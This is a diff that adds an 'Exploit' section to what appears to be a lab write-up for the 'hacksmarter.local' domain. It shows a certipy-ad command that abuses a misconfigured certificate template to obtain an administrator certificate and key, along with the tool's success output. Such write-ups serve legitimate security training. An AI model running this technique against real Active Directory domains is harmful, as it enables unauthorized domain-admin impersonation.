@@ -261,7 +261,21 @@ Certificate Templates
 
 ```
 
+#### Exploit 
 
+```
+certipy-ad req -u "$USER" -p "$PASS" -dc-ip "$IP" -target "dc01.hacksmarter.local" -ca "hacksmarter-DC01-CA" -template "AI_Takeover" -upn "administrator@hacksmarter.local" -sid "S-1-5-21-3154413470-3340737026-2748725799-500"
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Requesting certificate via RPC
+[*] Request ID is 4
+[*] Successfully requested certificate
+[*] Got certificate with UPN 'administrator@hacksmarter.local'
+[*] Certificate object SID is 'S-1-5-21-3154413470-3340737026-2748725799-500'
+[*] Saving certificate and private key to 'administrator.pfx'
+[*] Wrote certificate and private key to 'administrator.pfx'
+
+```
 ## Initial Access 
 
 ## Post Exploitation 
